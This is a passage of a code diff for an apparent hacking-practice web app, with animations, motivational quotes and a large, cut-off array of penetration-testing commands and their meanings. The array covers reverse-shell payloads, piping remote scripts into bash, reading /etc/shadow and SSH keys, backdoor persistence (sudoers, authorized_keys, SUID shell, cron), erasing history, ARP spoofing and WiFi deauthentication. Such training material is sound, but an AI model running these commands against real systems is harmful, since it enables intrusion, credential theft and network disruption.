+  btn.textContent = soundOn ? '🔊 ON' : '🔇 OFF';
+  btn.classList.toggle('on', soundOn);
+}
+
+// ═══════════════════════════════════════════════
+// PARTICLE BURST
+// ═══════════════════════════════════════════════
+const burstCanvas = document.getElementById('burst-canvas');
+const bctx = burstCanvas.getContext('2d');
+let particles = [];
+function resizeBurst() { burstCanvas.width=window.innerWidth; burstCanvas.height=window.innerHeight; }
+resizeBurst(); window.addEventListener('resize',resizeBurst);
+
+function spawnBurst(x,y) {
+  const colors=['#00d4ff','#ffffff','#39ff14','#00d4ff']; 
+  for (let i=0;i<24;i++) {
+    const angle=(Math.PI*2*i)/24+Math.random()*0.3;
+    const speed=2+Math.random()*5;
+    particles.push({x,y,vx:Math.cos(angle)*speed,vy:Math.sin(angle)*speed-2,life:1,decay:0.022+Math.random()*0.018,size:3+Math.random()*4,color:colors[Math.floor(Math.random()*colors.length)]});
+  }
+}
+function animateBurst() {
+  bctx.clearRect(0,0,burstCanvas.width,burstCanvas.height);
+  particles=particles.filter(p=>p.life>0);
+  for (const p of particles) {
+    bctx.beginPath(); bctx.arc(p.x,p.y,p.size*p.life,0,Math.PI*2);
+    let hex = p.color.replace('#', '');
+    let r = parseInt(hex.substring(0, 2), 16);
+    let g = parseInt(hex.substring(2, 4), 16);
+    let b = parseInt(hex.substring(4, 6), 16);
+    bctx.fillStyle = `rgba(${r},${g},${b},${p.life})`;
+    bctx.fill(); p.x+=p.vx; p.y+=p.vy; p.vy+=0.15; p.life-=p.decay;
+  }
+  requestAnimationFrame(animateBurst);
+}
+animateBurst();
+
+// ═══════════════════════════════════════════════
+// LEFT BACKGROUND CANVAS
+// ═══════════════════════════════════════════════
+const bgCanvas = document.getElementById('bg-canvas');
+const bgCtx = bgCanvas.getContext('2d');
+let bubbles=[];
+function resizeBg() { bgCanvas.width=window.innerWidth; bgCanvas.height=window.innerHeight; }
+resizeBg(); window.addEventListener('resize',resizeBg);
+
+function makeBubble() {
+  const colors=['#2657eb','#00d4ff','#00d4ff','#ffffff']; 
+  const maxX = bgCanvas.width * 0.7;
+  bubbles.push({
+    x:Math.random()*maxX, y:bgCanvas.height+30,
+    r:2+Math.random()*10, speed:0.5+Math.random()*1.5, drift:(Math.random()-0.5)*0.5,
+    color:colors[Math.floor(Math.random()*colors.length)], alpha:0.04+Math.random()*0.1
+  });
+}
+setInterval(makeBubble,110);
+
+let scanY=0;
+function drawBg() {
+  const ctx=bgCtx; ctx.clearRect(0,0,bgCanvas.width,bgCanvas.height);
+  const W=bgCanvas.width*0.7; const H=bgCanvas.height;
+  ctx.strokeStyle='#00d4ff'; ctx.lineWidth=0.5; ctx.globalAlpha=0.03;
+  const gs=50;
+  for(let x=0;x<W;x+=gs){ctx.beginPath();ctx.moveTo(x,0);ctx.lineTo(x,H);ctx.stroke()}
+  for(let y=0;y<H;y+=gs){ctx.beginPath();ctx.moveTo(0,y);ctx.lineTo(W,y);ctx.stroke()}
+  ctx.globalAlpha=0.05; ctx.fillStyle='#00d4ff'; ctx.fillRect(0,scanY,W,2);
+  scanY=(scanY+1.1)%H;
+  ctx.globalAlpha=1;
+  for(let i=bubbles.length-1;i>=0;i--) {
+    const b=bubbles[i];
+    ctx.beginPath(); ctx.arc(b.x,b.y,b.r,0,Math.PI*2);
+    ctx.strokeStyle=b.color; ctx.lineWidth=1; ctx.globalAlpha=b.alpha; ctx.stroke();
+    b.y-=b.speed; b.x+=b.drift+Math.sin(b.y/40)*0.4;
+    if(b.y<-50) bubbles.splice(i,1);
+  }
+  ctx.globalAlpha=1;
+  requestAnimationFrame(drawBg);
+}
+drawBg();
+
+// ═══════════════════════════════════════════════
+// RIGHT BACKGROUND CANVAS — Rainbow Bubbles
+// ═══════════════════════════════════════════════
+const rCanvas = document.getElementById('r-bg-canvas');
+const rCtx = rCanvas.getContext('2d');
+let rBubbles = [];
+let hueShift = 0;
+
+function resizeRBg() { 
+  const rightPanel = document.getElementById('right-panel');
+  if(rightPanel) {
+    rCanvas.width = rightPanel.clientWidth; 
+    rCanvas.height = rightPanel.clientHeight; 
+  }
+}
+window.addEventListener('resize', resizeRBg);
+setTimeout(resizeRBg, 100);
+
+function makeRBubble() {
+  if(rCanvas.width === 0) return;
+  rBubbles.push({
+    x: Math.random() * rCanvas.width, 
+    y: rCanvas.height + 30,
+    r: 5 + Math.random() * 20, 
+    speed: 0.3 + Math.random() * 1.2, 
+    drift: (Math.random() - 0.5) * 0.8,
+    hueOffset: Math.random() * 60 
+  });
+}
+setInterval(makeRBubble, 200);
+
+function drawRBg() {
+  rCtx.clearRect(0, 0, rCanvas.width, rCanvas.height);
+  hueShift += 0.2; 
+  if(hueShift > 360) hueShift = 0;
+
+  for(let i = rBubbles.length - 1; i >= 0; i--) {
+    const b = rBubbles[i];
+    rCtx.beginPath(); 
+    rCtx.arc(b.x, b.y, b.r, 0, Math.PI*2);
+    rCtx.fillStyle = `hsla(${hueShift + b.hueOffset}, 100%, 50%, 0.06)`; 
+    rCtx.fill();
+    b.y -= b.speed; 
+    b.x += b.drift + Math.sin(b.y/50)*0.5;
+    if(b.y < -50) rBubbles.splice(i, 1);
+  }
+  requestAnimationFrame(drawRBg);
+}
+drawRBg();
+
+// ═══════════════════════════════════════════════
+// DATABASES (Quotes & Commands)
+// ═══════════════════════════════════════════════
+const MOTIVATION_QUOTES = [
+  { text: '// "The expert in anything was once a beginner."' },
+  { text: '// "Work hard so that i can sit in your flat by Felix."' },
+  { text: '// "If you want to go fast, go alone. If you want to go far, go together."' },
+  { text: '// "Smooth seas do not make skillful sailors. — African Proverb"' },
+  { text: '// "The lion does not turn around when a small dog barks. — African Proverb"' },
+  { text: '// "Until the lion has his own storyteller, the hunter will always have the best stories."' },
+  { text: '// "Rain beats a leopard\'s skin, but it does not wash out the spots. — African Proverb"' },
+  { text: '// "Wood already touched by fire is not hard to set alight. — African Proverb"' },
+  { text: '// "A small house will hold a hundred friends. — African Proverb"' },
+  { text: '// "If there is no enemy within, the enemy outside can do us no harm. — African Proverb"' },
+  { text: '// "The axe forgets; the tree remembers. — African Proverb"' },
+  { text: '// "He who threshes corn in the sun will eat it in the shade. — African Proverb"' },
+  { text: '// "It always seems impossible until it is done. — Nelson Mandela"' },
+  { text: '// "The greatest glory in living lies not in never falling, but in rising every time we fall. — Nelson Mandela"' },
+  { text: '// "Education is the most powerful weapon which you can use to change the world. — Nelson Mandela"' },
+  { text: '// "A winner is a dreamer who never gives up. — Nelson Mandela"' },
+  { text: '// "I learned that courage was not the absence of fear, but the triumph over it. — Nelson Mandela"' },
+  { text: '// "Live life as though nobody is watching, and express yourself as though everyone is listening. — Nelson Mandela"' },
+  { text: '// "He who feeds you, controls you. — Thomas Sankara"' },
+  { text: '// "We must dare to invent the future. — Thomas Sankara"' },
+  { text: '// "Those who want to exploit us are looking for weak points. We must close those cracks. — Thomas Sankara"' },
+  { text: '// "While revolutionaries as individuals can be murdered, you cannot kill ideas. — Thomas Sankara"' },
+  { text: '// "While we do not suffer to say goodbye, we must still respect the crossroad. — Chinua Achebe"' },
+  { text: '// "If you don\'t like someone\'s story, write your own. — Chinua Achebe"' },
+  { text: '// "A tiger does not proclaim his tigritude, he pounces. — Wole Soyinka"' },
+  { text: '// "The greatest threat to freedom is the absence of criticism. — Wole Soyinka"' },
+  { text: '// "Knowing yourself is the beginning of all wisdom. — Aristotle"' },
+  { text: '// "The only way to do great work is to love what you do. — Steve Jobs"' },
+  { text: '// "An unexamined life is not worth living. — Socrates"' },
+  { text: '// "Be yourself; everyone else is already taken. — Oscar Wilde"' },
+  { text: '// "We are what we repeatedly do. Excellence, then, is not an act, but a habit. — Will Durant"' },
+  { text: '// "Act as if what you do makes a difference. It does. — William James"' },
+  { text: '// "Speed is the product of skill. Skill is the product of practice."' },
+  { text: '// "Hack the planet — one keystroke at a time."' },
+  { text: '// "Persistence is the most powerful force on earth."' },
+  { text: '// "The shell doesn\'t care about your feelings. Accuracy first."' },
+  { text: '// "Every master was once a disaster. Keep pushing."' },
+  { text: '// "Root access is earned through hard work, not given."' },
+  { text: '// "First, solve the problem. Then, execute the shell."' },
+  { text: '// "Your cyber skills need continuous sharpening. Stay locked in."' },
+  { text: '// "Initiate: Do not wait for perfect conditions; start exactly where you are now."' },
+  { text: '// "Execute: Ideas are completely worthless without the discipline to bring them to life."' },
+  { text: '// "Momentum: Small daily actions accumulate into an unstoppable force over a long time."' },
+  { text: '// "Urgency: Treat your time as a finite asset that you cannot buy back."' },
+  { text: '// "Commitment: Stay true to your goals long after the initial mood has left you."' },
+  { text: '// "Persevere: Keep moving forward when the early excitement turns into a hard grind."' },
+  { text: '// "Resilience: Measure your success by how quickly you bounce back from sudden failure."' },
+  { text: '// "Fortitude: Develop the mental toughness required to withstand chaotic and difficult seasons."' },
+  { text: '// "Endure: Accept temporary discomfort as the necessary price for permanent, long-term growth."' },
+  { text: '// "Defiance: Refuse to let critics, statistics, or past mistakes dictate your future."' },
+  { text: '// "Intentionality: Direct your energy only toward things that yield a meaningful return."' },
+  { text: '// "Conviction: Stand firmly by your core values even when standing entirely alone."' },
+  { text: '// "Clarity: Strip away modern distractions to see exactly what you want to achieve."' },
+  { text: '// "Perspective: View every obstacle as an unpolished opportunity to learn a lesson."' },
+  { text: '// "Alignment: Ensure your daily habits match the future identity you want to build."' },
+  { text: '// "Transformation: Embrace the painful process of shedding old habits to build better ones."' },
+  { text: '// "Mastery: Focus on self-improvement instead of constantly competing with other people."' },
+  { text: '// "Compounding: Trust that tiny, invisible improvements create massive results over time."' },
+  { text: '// "Sovereignty: Take absolute, 100% ownership of your choices, reactions, and ultimate outcomes."' },
+  { text: '// "Legacy: Build something meaningful today that will outlast your physical presence tomorrow."' }
+
+];
+
+const COMMAND_HINTS = [
+  { type:'command', cmd:'nmap -sV -sC 10.10.10.1', meaning:'Run default scripts + version detection — standard blueprint recon scan' },
+  { type:'command', cmd:'nc -lvnp 4444', meaning:'Open an incoming netcat terminal listener to capture payload executions' },
+  { type:'command', cmd:'find / -perm -4000 2>/dev/null', meaning:'Scan system files structure looking for exploitable SUID binaries' },
+  { type:'command', cmd:'sudo -l', meaning:'Enumerate active sudo operational definitions for current context foothold' },
+  { type:'command', cmd:'cat /etc/passwd', meaning:'Examine user system definition mappings on host configuration setups' },
+  { type:'command', cmd:'python3 -c \'import pty; pty.spawn("/bin/bash")\'', meaning:'Upgrade simple reverse text shells into fully interactive TTY contexts' },
+  { type:'command', cmd:'gobuster dir -u http://10.10.10.1 -w common.txt', meaning:'Fuzz web parameters brute forcing common hidden address routes' },
+  { type:'command', cmd:'sqlmap -u "http://site/?id=1" --dbs', meaning:'Automate database structured query injection checking points' },
+  { type:'tip', cmd:'Always handle system noise errors: 2>/dev/null', meaning:'Hides forbidden error lines from messing with cleanly printed returns' },
+  { type:'tip', cmd:'Save standard terminal scans: -oN report.txt', meaning:'Ensures documentation workflows track historical assessment states' },
+];
+
+// Top Ticker (Hints/Tips) Logic
+const ALL_TICKER = shuffle_arr([...COMMAND_HINTS]);
+let tickerIndex = 0;
+let tickerActiveSlot = 'a'; 
+const TICKER_INTERVAL = 10000; 
+
+function shuffle_arr(arr) {
+  const a=[...arr];
+  for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]];}
+  return a;
+}
+
+function buildTickerCard(item) {
+  if (item.type === 'command') {
+    return `
+      <div class="ticker-type command"><div class="ticker-dot"></div>COMMAND TIP</div>
+      <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
+      <div class="ticker-meaning">${item.meaning}</div>
+    `;
+  } else {
+    return `
+      <div class="ticker-type tip"><div class="ticker-dot"></div>PRO TIP</div>
+      <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
+      <div class="ticker-meaning">${item.meaning}</div>
+    `;
+  }
+}
+
+function advanceTicker() {
+  const outSlot = tickerActiveSlot;
+  const inSlot  = outSlot === 'a' ? 'b' : 'a';
+  const outCard = document.getElementById('ticker-card-'+outSlot);
+  const inCard  = document.getElementById('ticker-card-'+inSlot);
+
+  if (!inCard || !outCard) return;
+
+  tickerIndex = (tickerIndex + 1) % ALL_TICKER.length;
+  const item = ALL_TICKER[tickerIndex];
+  inCard.innerHTML = buildTickerCard(item);
+  inCard.style.transition = 'none';
+  inCard.classList.remove('visible','exit');
+  inCard.style.transform = 'translateY(20px)';
+  inCard.style.opacity = '0';
+
+  requestAnimationFrame(() => {
+    requestAnimationFrame(() => {
+      outCard.style.transition = 'opacity 0.6s ease, transform 0.6s ease';
+      outCard.classList.add('exit');
+      outCard.classList.remove('visible');
+      inCard.style.transition = 'opacity 0.6s ease, transform 0.6s ease';
+      inCard.classList.add('visible');
+      tickerActiveSlot = inSlot;
+    });
+  });
+}
+
+function initTicker() {
+  const cardA = document.getElementById('ticker-card-a');
+  if(cardA && ALL_TICKER.length > 0) {
+    cardA.innerHTML = buildTickerCard(ALL_TICKER[0]);
+    cardA.classList.add('visible');
+  }
+  setInterval(advanceTicker, TICKER_INTERVAL);
+}
+
+// THE NEW MOTIVATION SPACE ENGINE (Every 15s)
+let motIndex = 0;
+function rotateMotivation() {
+  const el = document.getElementById('mot-text');
+  if (!el) return;
+  el.classList.remove('visible');
+  
+  setTimeout(() => {
+    el.textContent = MOTIVATION_QUOTES[motIndex].text;
+    el.classList.add('visible');
+    motIndex = (motIndex + 1) % MOTIVATION_QUOTES.length;
+  }, 1000); // Wait 1 second for the fade out before swapping text
+}
+
+function initMotivationSpace() {
+  rotateMotivation(); // Fire immediately
+  setInterval(rotateMotivation, 15000); // Re-occurs exactly every 15 seconds
+}
+
+
+// ═══════════════════════════════════════════════
+// COMMAND SYSTEM DATABASE
+// ═══════════════════════════════════════════════
+const COMMANDS = [
+  { cat:'linux', cmd:'whois target.com', meaning:'Query public registry databases for domain registration details' },
+  { cat:'linux', cmd:'dig axfr @://target.com target.com', meaning:'Attempt an unauthenticated DNS zone transfer to map host subdomains' },
+  { cat:'linux', cmd:'curl -I https://target.com', meaning:'Fetch HTTP response headers to identify web server software versions' },
+  { cat:'linux', cmd:'host -t mx target.com', meaning:'Extract mail exchange server records to identify email infrastructure' },
+  { cat:'linux', cmd:'nslookup -type=txt _://target.com', meaning:'Retrieve SPF records to analyze authorized email sending boundaries' },
+  { cat:'linux', cmd:'nmap -sV -sC -O -oA initial_scan 10.10.10.15', meaning:'Execute a comprehensive service version, script, and OS detection scan' },
+  { cat:'linux', cmd:'nmap -p- --min-rate 5000 10.10.10.15', meaning:'Rapidly scan all 65,535 TCP ports to discover hidden listening daemons' },
+  { cat:'linux', cmd:'netdiscover -r 192.168.1.0/24', meaning:'Actively discover live hosts on the local subnet using ARP requests' },
+  { cat:'linux', cmd:'smbclient -L //10.10.10.15/ -N', meaning:'Enumerate available SMB shares on a target without providing credentials' },
+  { cat:'linux', cmd:'nmap --script smb-vuln* -p 445 10.10.10.15', meaning:'Audit SMB services specifically for critical remote code execution flaws' },
+  { cat:'linux', cmd:'rpcinfo -p 10.10.10.15', meaning:'Query the RPC bind service to map active internal system functions' },
+  { cat:'linux', cmd:'snmpwalk -v2c -c public 10.10.10.15', meaning:'Extract operational metrics and device details via simple network protocols' },
+  { cat:'linux', cmd:'onesixtyone -c community.txt 10.10.10.15', meaning:'Brute-force SNMP community strings using a targeted dictionary file' },
+  { cat:'linux', cmd:'ffuf -w /usr/share/wordlists/dirb/common.txt -u http://10.10.10', meaning:'Fuzz web directory pathways to uncover unlinked files and directories' },
+  { cat:'linux', cmd:'gobuster vhost -u http://target.local -w subdomains.txt', meaning:'Brute-force virtual hosts to discover internal subdomains on a web server' },
+  { cat:'linux', cmd:'searchsploit eternalblue', meaning:'Query the local Exploit Database archive for public vulnerability code' },
+  { cat:'linux', cmd:'msfconsole -q', meaning:'Initialize the Metasploit Framework console in quiet operational mode' },
+  { cat:'linux', cmd:'hydra -l admin -P passwords.txt 10.10.10.15 ssh', meaning:'Execute a parallelized dictionary attack against an SSH authentication daemon' },
+  { cat:'linux', cmd:'medusa -h 10.10.10.15 -u root -P rockyou.txt -M ftp', meaning:'Launch a fast, modular brute-force attack against FTP credentials' },
+  { cat:'linux', cmd:'sqlmap -u "http://10.10.10" --dbs', meaning:'Automate database exploitation to extract backend database schemas' },
+  { cat:'linux', cmd:'msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f elf > shell.elf', meaning:'Generate a payload containing an executable Linux reverse shell' },
+  { cat:'linux', cmd:'nc -lvnp 9001', meaning:'Bind a local Netcat listener to intercept an inbound shell callback' },
+  { cat:'linux', cmd:'python3 -m http.server 80', meaning:'Spawn a temporary web server to host exploitation tools and payloads' },
+  { cat:'linux', cmd:'wget http://10.10.14 -O /tmp/linpeas.sh', meaning:'Download a privilege escalation automation script into volatile memory space' },
+  { cat:'linux', cmd:'curl http://10.10.14 | bash', meaning:'Pipe a remotely hosted shell script straight into the memory of a local interpreter' },
+  { cat:'linux', cmd:'python3 -c \'import pty; pty.spawn("/bin/bash")\'', meaning:'Upgrade a restricted terminal session into a fully interactive PTY environment' },
+  { cat:'linux', cmd:'export TERM=xterm', meaning:'Configure terminal environment variables to support standard screen clearing sequences' },
+  { cat:'linux', cmd:'stty raw -echo; fg', meaning:'Pass raw terminal controls to stabilize shells and enable autocomplete features' },
+  { cat:'linux', cmd:'uname -a', meaning:'Print complete kernel details to verify system architecture and version defects' },
+  { cat:'linux', cmd:'cat /etc/issue', meaning:'Identify the exact Linux distribution flavor running on the system host' },
+  { cat:'linux', cmd:'ps aux | grep root', meaning:'Enumerate active system processes operating with root-level privileges' },
+  { cat:'linux', cmd:'find / -writable -type d 2>/dev/null', meaning:'Scan file architecture tracking world-writable directory scopes' },
+  { cat:'linux', cmd:'find / -user root -perm -4000 -exec ls -ld {} \\; 2>/dev/null', meaning:'Locate binaries containing SUID bits executing with high privilege roots' },
+  { cat:'linux', cmd:'sudo -l', meaning:'Enumerate explicit root commands granted by the current sudoers configuration' },
+  { cat:'linux', cmd:'cat /etc/crontab', meaning:'Inspect automated clock daemons running routine maintenance actions' },
+  { cat:'linux', cmd:'ls -la /home/*/.ssh/', meaning:'Inspect user homes searching for exposed private cryptographic keys' },
+  { cat:'linux', cmd:'cat /root/.bash_history', meaning:'Analyze historical administrator command sequences for leaked secrets' },
+  { cat:'linux', cmd:'grep -ri "password" /etc/ 2>/dev/null', meaning:'Recursively sweep central configuration nodes for unencrypted string secrets' },
+  { cat:'linux', cmd:'docker images', meaning:'Review local containers for escaping channels or credential reuse avenues' },
+  { cat:'linux', cmd:'lsmod', meaning:'List loaded system kernel segments searching for structural entry vectors' },
+  { cat:'linux', cmd:'ssh -i id_rsa user@10.10.10.16', meaning:'Leverage a stolen private key to authenticate against internal hosts' },
+  { cat:'linux', cmd:'ssh -L 8080:127.0.0.1:80 user@10.10.10.16', meaning:'Tunnel a local port through SSH to access firewalled network interfaces' },
+  { cat:'linux', cmd:'socat TCP4-LISTEN:8080,fork TCP4:10.10.10.17:80', meaning:'Relay localized port requests deeper into segmented architecture branches' },
+  { cat:'linux', cmd:'arp -a', meaning:'Dump dynamic neighbor lists mapping out nearby network targets' },
+  { cat:'linux', cmd:'ip route', meaning:'Display the kernel routing table to find internal subnet interfaces' },
+  { cat:'linux', cmd:'(crontab -l ; echo "* * * * * /tmp/shell.sh") | crontab -', meaning:'Inject a persistent, minute-interval background job into user profile timers' },
+  { cat:'linux', cmd:'echo "ssh-rsa AAAAB3... hacker@attack" >> ~/.ssh/authorized_keys', meaning:'Append a custom public key to bypass subsequent host authentication bounds' },
+  { cat:'linux', cmd:'echo "user ALL=(ALL:ALL) NOPASSWD:ALL" >> /etc/sudoers', meaning:'Corrupt sudo configuration blueprints to permanently permit raw root overrides' },
+  { cat:'linux', cmd:'cp /bin/bash /tmp/.backdoor && chmod +s /tmp/.backdoor', meaning:'Clone a root-owned shell asset hiding an enabled SUID privilege handle' },
+  { cat:'linux', cmd:'ln -sf /dev/null ~/.bash_history', meaning:'Link transaction records to null paths preventing system log tracking' },
+  { cat:'linux', cmd:'curl -sk http://bank.local/api/v1 -H "Authorization: Bearer TOKEN"', meaning:'Query a REST API endpoint securely bypassing certificate flags' },
+  { cat:'linux', cmd:'grep -r "db_password" /var/www/html/ 2>/dev/null', meaning:'Hunt web deployment directory paths searching for configuration strings' },
+  { cat:'linux', cmd:'find /var/www/html -name ".env" 2>/dev/null', meaning:'Locate configuration variable profiles containing system secrets' },
+  { cat:'linux', cmd:'ss -tlnp | grep :443', meaning:'Verify service handlers monitoring incoming secure web packets' },
+  { cat:'linux', cmd:'find / -perm -4000 2>/dev/null', meaning:'Extract internal file architecture objects loaded with elevated SUID parameters' },
+  { cat:'linux', cmd:'cat /etc/passwd', meaning:'Review access account distributions cataloged inside core system mapping maps' },
+  { cat:'linux', cmd:'cat /etc/shadow', meaning:'Read encrypted credential profiles from protected internal databases' },
+  { cat:'linux', cmd:'sudo -l', meaning:'Enumerate operations current workspace authentication parameters allow' },
+  { cat:'linux', cmd:'id', meaning:'Examine active scope definitions, operational numbers, and access rings' },
+  { cat:'linux', cmd:'nc -lvnp 4444', meaning:'Bind a network listening socket capturing remote connection pipes' },
+  { cat:'linux', cmd:'python3 -m http.server 8080', meaning:'Spin up instant network file distribution parameters across port profiles' },
+  { cat:'windows', cmd:'ipconfig /all', meaning:'Dump extensive configuration analytics for active networking adaptors' },
+  { cat:'windows', cmd:'net user administrator', meaning:'Audit membership permissions specified on central administrative users' },
+  { cat:'windows', cmd:'whoami /priv', meaning:'Investigate authorization profiles linked with active shell token items' },
+  { cat:'windows', cmd:'systeminfo', meaning:'Query operational build targets, patches applied, and physical stats' },
+  { cat:'windows', cmd:'powershell -ep bypass', meaning:'Start alternative object interfaces overriding processing rules' },
+  { cat:'windows', cmd:'certutil -urlcache -split -f http://10.10.10.1/file.exe C:\\Temp\\file.exe', meaning:'Retrieve digital payloads directly leveraging systemic file engines' },
+  { cat:'network', cmd:'traceroute -I 10.10.10.1', meaning:'Send ICMP echo requests to map layer-3 hop paths across network gateways' },
+  { cat:'network', cmd:'fping -g 10.10.10.0/24 -a 2>/dev/null', meaning:'Launch high-speed parallel ICMP sweeps to output active host IP addresses' },
+  { cat:'network', cmd:'onesixtyone -c public -i hosts.txt', meaning:'Brute force SNMP endpoints across multiple target IPs concurrently' },
+  { cat:'network', cmd:'nmap -sn --dns-servers 10.10.10.2 10.10.10.0/24', meaning:'Perform a ping sweep leveraging an internal DNS server to map hostnames' },
+  { cat:'network', cmd:'snmpwalk -v3 -l authPriv -u admin -a SHA -A pass -x AES -X pass 10.10.10.1', meaning:'Query protected SNMPv3 system matrices using cryptographic authentication pairs' },
+  { cat:'network', cmd:'tcpdump -i eth0 "tcp port 80 and (tcp[tcpflags] & tcp-syn != 0)"', meaning:'Filter raw packet streams to capture incoming TCP connection synchronizations' },
+  { cat:'network', cmd:'tshark -i eth0 -Y "http.request.method == POST" -T fields -e http.file_name', meaning:'Parse live console packet captures to dump web application POST request files' },
+  { cat:'network', cmd:'ngrep -d eth0 "password" tcp port 21', meaning:'Apply regular expression grep matchers to live plaintext FTP network traffic' },
+  { cat:'network', cmd:'netsniff-ng --in eth0 --out /tmp/dump.pcap --bind-cpu 0', meaning:'Deploy zero-copy network analyzers tied to CPU cores to prevent packet loss' },
+  { cat:'network', cmd:'tcpdump -i eth0 -v proto 2', meaning:'Monitor structural transport paths tracking raw IGMP multicast management packets' },
+  { cat:'network', cmd:'arpspoof -i eth0 -t 10.10.10.15 10.10.10.1', meaning:'Poison local ARP caches to position interceptors between hosts and gateways' },
+  { cat:'network', cmd:'bettercap -iface eth0 -eval "net.probe on; arp.spoof on"', meaning:'Initialize an automated environment targeting local network asset injection sweeps' },
+  { cat:'network', cmd:'dnschef --interface 127.0.0.1 --fakeip 10.10.14.2 --fakedomains target.com', meaning:'Spawn a rogue DNS proxy server returning malicious mapping records to victims' },
+  { cat:'network', cmd:'macchanger -r eth0', meaning:'Randomize physical network interface addresses to defeat static MAC filtering systems' },
+  { cat:'network', cmd:'ettercap -T -q -M arp:remote /10.10.10.15// /10.10.10.1//', meaning:'Launch text-based text interceptors to silently split network communication paths' },
+  { cat:'network', cmd:'yersinia dtp -attack 1', meaning:'Broadcast malicious Dynamic Trunking Protocol signals to force switch port modes' },
+  { cat:'network', cmd:'yersinia hsrp -attack 1', meaning:'Inject high-priority HSRP packets to hijack default virtual gateway routes' },
+  { cat:'network', cmd:'nmap -sS -Pn -f --mtu 16 10.10.10.1', meaning:'Fragment stateful network packets into tiny chunks to slip past firewalls' },
+  { cat:'network', cmd:'nmap -sS -D RND:10 10.10.10.1', meaning:'Obfuscate real scanning origins by mixing requests inside random decoy streams' },
+  { cat:'network', cmd:'hping3 -S -p 80 -c 1 --spoof 10.10.10.99 10.10.10.1', meaning:'Craft isolated raw TCP SYN packets embedded with fake origin IP configurations' },
+  { cat:'network', cmd:'hping3 --scan 1-1024 -V -S 10.10.10.1', meaning:'Execute custom packet-crafted TCP SYN tracking across active network sockets' },
+  { cat:'network', cmd:'nmap --source-port 53 10.10.10.1', meaning:'Force outbound traffic through DNS ports to bypass primitive ACL rules' },
+  { cat:'network', cmd:'airmon-ng start wlan0', meaning:'Toggle local wireless network chips into un-allocated promiscuous monitor loops' },
+  { cat:'network', cmd:'airodump-ng --band abg wlan0mon', meaning:'Sweep global frequency spectrums tracking nearby physical wireless access setups' },
+  { cat:'network', cmd:'airodump-ng -c 6 --bssid 00:11:22:33:44:55 -w /tmp/wpa wlan0mon', meaning:'Lock receiver nodes onto specific channels to record incoming WPA handshakes' },
+  { cat:'network', cmd:'aireplay-ng --deauth 10 -a 00:11:22:33:44:55 -c 66:77:88:99:AA:BB wlan0mon', meaning:'Broadcast rogue disassociation packets to force clients off target networks' },
+  { cat:'network', cmd:'aircrack-ng -w passwords.txt -b 00:11:22:33:44:55 /tmp/wpa-01.cap', meaning:'Process offline dynamic authentication logs targeting local WPA matrix keys' },
+  { cat:'network', cmd:'wifite --kill --dict passwords.txt', meaning:'Initialize automated scripts to weaponize local wireless frequency card vectors' },
+  { cat:'network', cmd:'mdk4 wlan0mon d -B 00:11:22:33:44:55', meaning:'Launch continuous flood attacks to completely jam target wireless access nodes' },
+  { cat:'network', cmd:'reaver -i wlan0mon -b 00:11:22:33:44:55 -vv -K 1', meaning:'Exploit registrar vulnerabilities targeting internal WPS device configuration PINs' },
+  { cat:'network', cmd:'socat TCP-LISTEN:4444,fork SOCKS4a:10.10.14.2:target.local:80,socksport=9050', meaning:'Bridge localized port relays straight across backend internal SOCKS entry tunnels' },
+  { cat:'network', cmd:'ptunnel -p 10.10.14.2 -lp 8000 -da 10.10.10.1 -dp 80', meaning:'Encapsulate raw network data fields straight inside deep ICMP echo request systems' },
+  { cat:'network', cmd:'iodine -f -T TXT 10.10.14.2 ://target.com', meaning:'Spawn a network layer interface routing traffic completely inside DNS TXT objects' },
+  { cat:'network', cmd:'ssh -w 0:0 root@10.10.14.2', meaning:'Establish raw Layer-3 TUN channel interfaces directly over secure shell links' },
+  { cat:'network', cmd:'plink.exe -R 4445:127.0.0.1:4445 developer@10.10.14.2', meaning:'Map terminal interfaces inside restricted corporate spaces back to operator rigs' },
+  { cat:'network', cmd:'macof -i eth0 -n 100000', meaning:'Flood network switch memory allocation tables with random MAC data maps' },
+  { cat:'network', cmd:'dhcpdrop -i eth0 -t 00:11:22:33:44:55', meaning:'Send malicious DHCP releases to drop victim network configurations' },
+  { cat:'network', cmd:'nmap --script broadcast-dhcp-discover', meaning:'Broadcast mock initialization configurations mapping reachable local IP servers' },
+  { cat:'network', cmd:'tcpdump -i eth0 -nn vlan', meaning:'Monitor underlying trunk data frames tracking hidden tagged VLAN packet channels' },
+  { cat:'network', cmd:'ip link add link eth0 name eth0.10 type vlan id 10', meaning:'Inject custom virtual network connections tied onto isolated internal VLAN scopes' },
+  { cat:'network', cmd:'iptables -A INPUT -p tcp --dport 1337 -j ACCEPT', meaning:'Modify localized processing tables allowing arbitrary access to restricted ports' },
+  { cat:'network', cmd:'iptables -t nat -A PREROUTING -p tcp --dport 80 -j REDIRECT --to-port 8080', meaning:'Reroute standard inbound transport packets into localized auditing software tools' },
+  { cat:'network', cmd:'route add -net 172.16.5.0 netmask 255.255.255.0 gw 10.10.10.254', meaning:'Inject custom interface instructions targeting hidden internal infrastructure wings' },
+  { cat:'network', cmd:'ufw allow from 10.10.14.2 to any port 22 proto tcp', meaning:'Manipulate simplified network perimeter configurations to safely pass attack systems' },
+  { cat:'network', cmd:'nft add rule ip filter input tcp dport 22 ct state new meter ratelimit { ip saddr timeout 1s limit rate 10/second } accept', meaning:'Construct kernel-level tracking nodes to prevent network monitoring from detecting scans' },
+  { cat:'network', cmd:'ip rule add from 10.10.10.50 table 100', meaning:'Create deep tactical routing table definitions overriding central topology configurations' },
+  { cat:'network', cmd:'sysctl -w net.ipv4.ip_forward=1', meaning:'Alter central system operational loops enabling live cross-network packet passing' },
+  { cat:'network', cmd:'ip neighbor add proxy 10.10.10.15 dev eth0', meaning:'Force internal protocol interfaces to accept traffic for proxy targets' },
+  { cat:'network', cmd:'arping -c 3 -I eth0 -D 10.10.10.15', meaning:'Broadcast link-layer probe signals tracking IP address collision errors' },
+  { cat:'network', cmd:'tcpdump -i eth0 -c 100 \'ip proto \\icmp\'', meaning:'Isolate operational traffic segments tracking raw diagnostic connection lines' },
+  { cat:'network', cmd:'nmap -sC -sV 10.10.10.1', meaning:'Execute foundational configuration logic checking service information targets' },
+  { cat:'network', cmd:'nmap -p- --min-rate 5000 10.10.10.1', meaning:'Audit all structural network connection channels at high speed thresholds' },
